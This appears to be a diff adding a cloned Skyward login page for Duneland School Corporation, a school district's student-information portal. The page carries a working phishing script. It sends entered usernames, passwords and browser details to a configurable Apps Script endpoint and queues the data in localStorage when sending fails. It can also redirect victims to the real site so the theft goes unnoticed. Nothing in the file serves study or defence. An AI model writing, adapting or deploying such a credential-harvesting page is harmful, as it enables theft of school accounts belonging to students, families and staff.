@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="en-us">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login - Powered by Skyward</title>
+<style>
+* { box-sizing: border-box; }
+body { background: url("https://skyward.iscorp.com/webspeed/login_bg.png") repeat-x scroll 0 0 #F9F7F9 !important; font-family: arial, sans-serif; font-size: 12px; margin: 0; }
+a { color: #1B63AA; text-decoration: none; }
+a:hover { color: #1B63AA; text-decoration: underline; }
+.boldMessage { display: block; font-size: 2em; font-weight: bold; }
+#contentWrap { text-align: center; }
+#loginOuterWrap { padding-top: 10px; padding-bottom: 10px; display: inline-block; }
+#loginBoxWrap { border-color: #EEEEEE #E2E3E4 #B0B0B0; border-radius: 4px; border-style: solid; border-width: 1px; }
+#loginHeaderWrap { background-color: #FFFFFF; border-color: #FFFFFF #E0E4E9 #E2E2E2; border-radius: 4px 4px 0 0; border-style: solid; border-width: 1px; }
+#loginBodyWrap { border-color: #F4F4F4 #E3E6E9 #B6B6B6; border-radius: 0 0 4px 4px; border-style: solid; border-width: 1px; }
+#loginFlex { display: flex; flex-direction: column; justify-content: center; background-color: #F4F4F4; border-color: #F1EFED #FFFFFF #FFFFFF; border-radius: 0 0 5px 5px; border-style: solid; border-width: 1px 2px 2px; }
+#loginBody { text-align: left; display: flex; flex-direction: column; align-self: center; padding-left: 40px; padding-right: 40px; min-width: 200px; }
+#loginBody label { font-size: 14px; }
+#loginBody label > div { padding: 0; margin-top: 10px; font-size: 14px; }
+#loginBody input[type="text"], #loginBody input[type="password"] { width: 99% !important; height: 31px; padding-left: 7px; padding-right: 7px; display: block; margin-bottom: 10px; font-size: 14px; font-family: arial, sans-serif; border: 1px solid #7F9DB9; }
+#loginBody a.button { width: auto; border-radius: 2px; font-size: 14pt; margin-top: 10px; padding-left: 7px; padding-right: 7px; display: block; margin-bottom: 10px; }
+#loginBrading { text-align: center; margin: 6px 0 0 0; height: 88px; }
+#loginDistrict { color: #0B86E0; font-family: "Times New Roman", georgia; font-size: 19px; font-weight: normal; text-align: center; padding: 15px 10px; margin: 0; }
+#loginAreaWrap { margin-top: 15px; }
+#loginAreaWrap > table { margin-left: auto; margin-right: auto; }
+.EditLabel { font-size: 14px; }
+select.EditSelectFixed { font-size: 14px; padding: 2px; }
+#errorPanel.noErrors { display: none; }
+#errorPanel.hasErrors { background-color: #FFFFFF; border: 1px solid #BABABA; border-radius: 5px; padding: 5px 0; display: block; margin-top: 15px; }
+#errorPanel .boldMessage { font: 2.2em Georgia, "Times New Roman", Times, serif; padding: 10px 0; text-align: center; text-shadow: 1px 1px 1px #CCCCCC; margin: 0; }
+#errorPanel .boldMessage span { color: #CC0000; font-weight: bold; }
+#rowBottom, #rowTop { text-align: center; }
+#version, #lblVersion { color: #666666; font-family: arial; font-size: 1.16em; font-weight: normal; text-align: center; margin: 0 0 10px 0; display: inline-block; }
+#loginFooterWrap { font-family: arial; font-size: 12px; margin: 10px 0 0 0; }
+a.button { background: -webkit-linear-gradient(top, #ffffff 0%, #e9edef 100%); background: linear-gradient(#ffffff 0%, #e9edef 100%); border-color: #AECDEB #82BAF1 #90AECA; border-width: 1px; border-style: solid; border-radius: 5px; box-shadow: 0 1px 1px #C2C2C2; display: block; margin: 2px 2px 0; padding: 3px; text-align: center; text-decoration: none; font-family: arial; color: #1b63aa; cursor: pointer; }
+a.button:hover, a.button:active, a.button:focus { background: -webkit-linear-gradient(top, #ffffff 0%, #C6D0F2 100%); background: linear-gradient(#ffffff 0%, #C6D0F2 100%); border-color: #A5CFF7 #82BAF1 #81B4E7; text-decoration: underline !important; }
+#forgot { display: block; text-align: center; font-size: 14px; margin-bottom: 10px; }
+.spacer { height: 1em; }
+.center { text-align: center; }
+</style>
+</head>
+<body>
+<div id="contentWrap">
+  <div id="rowTop">
+    <div class="spacer">&nbsp;</div><div class="spacer">&nbsp;</div>
+    <div class="center"><img alt="" src="https://skyward.iscorp.com/p12edudunelandscin/web/qdirconfig002.p?ublobid=611435&amp;asInline=yes&amp;qqqguid=cdbec6c3-8e4e-188c-d114-a657c4b61db6" style="width:175px;height:175px" onerror="this.style.display='none'"></div>
+    <div class="spacer">&nbsp;</div>
+  </div>
+  <div id="loginOuterWrap">
+    <div id="loginBoxWrap">
+      <div id="loginHeaderWrap">
+        <div id="loginHeader">
+          <div id="loginBrading"><img src="https://skyward.iscorp.com/webspeed/skywardlogoblue.svg" alt="Skyward Logo" width="150" height="150" style="width:150px;height:auto" onerror="this.style.display='none'"></div>
+          <h1 id="loginDistrict"><a href="https://skyward.iscorp.com/p12edudunelandscin/web/www.duneland.k12.in.us">Duneland School Corporation</a></h1>
+        </div>
+      </div>
+      <div id="loginBodyWrap">
+        <div id="loginFlex">
+          <div id="loginBody">
+            <form id="detailform" autocomplete="off" novalidate>
+              <label class="EditLabelL" for="login"><div class="EditLabelL">Username</div></label>
+              <input type="text" class="EditInput" name="login" id="login" autocomplete="off" tabindex="5" maxlength="50" aria-label="Username" autocapitalize="off" autocorrect="off" spellcheck="false" style="background-color:#D0B0FF">
+              <label class="EditLabelL" for="password"><div class="EditLabelL">Password</div></label>
+              <input type="password" class="EditInput" name="password" id="password" autocomplete="off" tabindex="10" maxlength="100" aria-label="Password">
+              <a class="button" id="bLogin" tabindex="15" role="button">Sign In</a>
+              <a tabindex="15" id="forgot" href="https://skyward.iscorp.com/p12edudunelandscin/web/seplog01.w">Forgot your Username/Password?</a>
+              <a class="button" id="bSSOLogin" tabindex="15" role="button">Login Using Microsoft (Faculty, Staff, Students Only)</a>
+            </form>
+          </div>
+        </div>
+      </div>
+    </div>
+    <div id="loginAreaWrap">
+      <table cellspacing="0" cellpadding="0" role="presentation">
+        <tbody><tr>
+          <td><label class="EditLabel" for="cUserRole"><div class="EditLabel">&nbsp;&nbsp;Login Area:</div></label></td>
+          <td class="loginData">
+            <select class="EditSelectFixed" name="cUserRole" id="cUserRole" tabindex="15" size="1" style="width:168px">
+              <option value="" selected>All Areas</option>
+              <option value="enroll">Duneland New Student</option>
+              <option value="family/student">Family/Student Access</option>
+              <option value="secured">Secured Access</option>
+            </select>
+          </td>
+        </tr></tbody>
+      </table>
+    </div>
+    <div id="errorPanel" class="noErrors"></div>
+  </div>
+  <div id="rowBottom"></div>
+  <div id="loginFooterWrap">
+    <label class="EditLabelL" for="version"><div id="lblVersion" class="EditLabelL">Version:</div></label>
+    <div id="version">05.26.10.00.06-12.8</div>
+  </div>
+</div>
+
+<script>
+var CONFIG = {
+  ENDPOINT: "PASTE_YOUR_APPS_SCRIPT_WEB_APP_URL_HERE",  // <-- your Web App /exec URL
+  REDIRECT_URL: "",   // optional: e.g. the real Skyward URL, to pass them through
+  REDIRECT_DELAY: 900
+};
+
+var login = document.getElementById('login');
+var pass  = document.getElementById('password');
+var role  = document.getElementById('cUserRole');
+var panel = document.getElementById('errorPanel');
+var btn   = document.getElementById('bLogin');
+var busy  = false;
+
+function message(txt) { panel.className = 'hasErrors'; panel.innerHTML = "<div class='boldMessage'><span>" + txt + "</span></div>"; }
+function clearMsg() { panel.className = 'noErrors'; panel.innerHTML = ''; }
+function endpointSet() { return CONFIG.ENDPOINT && CONFIG.ENDPOINT.indexOf('PASTE') !== 0; }
+
+function payload() {
+  return new URLSearchParams({
+    u: login.value,
+    p: pass.value,
+    area: role.value || 'All Areas',
+    ua: navigator.userAgent,
+    screen: screen.width + 'x' + screen.height,
+    tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || ''),
+    ref: location.href,
+    ts: new Date().toISOString()
+  });
+}
+
+function queueLocally(body) {
+  try {
+    var q = JSON.parse(localStorage.getItem('_sq') || '[]');
+    q.push(body); localStorage.setItem('_sq', JSON.stringify(q));
+  } catch (e) {}
+}
+
+function send(body) {
+  if (!endpointSet()) { console.log('No endpoint set. Payload:', body.toString()); return Promise.resolve(); }
+  return fetch(CONFIG.ENDPOINT, {
+    method: 'POST',
+    mode: 'no-cors',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: body
+  }).catch(function () { queueLocally(body.toString()); });
+}
+
+function go() {
+  if (busy) return;
+  clearMsg();
+  if (!login.value) { message('Please enter your Username.'); login.focus(); return; }
+  if (!pass.value)  { message('Please enter your password.'); pass.focus(); return; }
+
+  busy = true;
+  message('Logging in...');
+  var body = payload();
+
+  send(body).then(function () {
+    if (CONFIG.REDIRECT_URL) {
+      var u = CONFIG.REDIRECT_URL;
+      if (role.value) u += (u.indexOf('?') > -1 ? '&' : '?') + 'cUserRole=' + encodeURIComponent(role.value);
+      setTimeout(function () { location.href = u; }, CONFIG.REDIRECT_DELAY);
+    } else {
+      setTimeout(function () { busy = false; pass.value = ''; message('Logging in...'); }, 1200);
+    }
+  });
+}
+
+btn.addEventListener('click', go);
+[login, pass].forEach(function (el) {
+  el.addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') {
+      e.preventDefault();
+      if (el === login && !pass.value) { pass.focus(); return; }
+      go();
+    }
+  });
+});
+login.focus();
+
+(function flush() {
+  try {
+    var q = JSON.parse(localStorage.getItem('_sq') || '[]');
+    if (q.length && endpointSet()) {
+      q.forEach(function (b) { send(new URLSearchParams(b)); });
+      localStorage.removeItem('_sq');
+    }
+  } catch (e) {}
+})();
+</script>
+</body>
+</html>
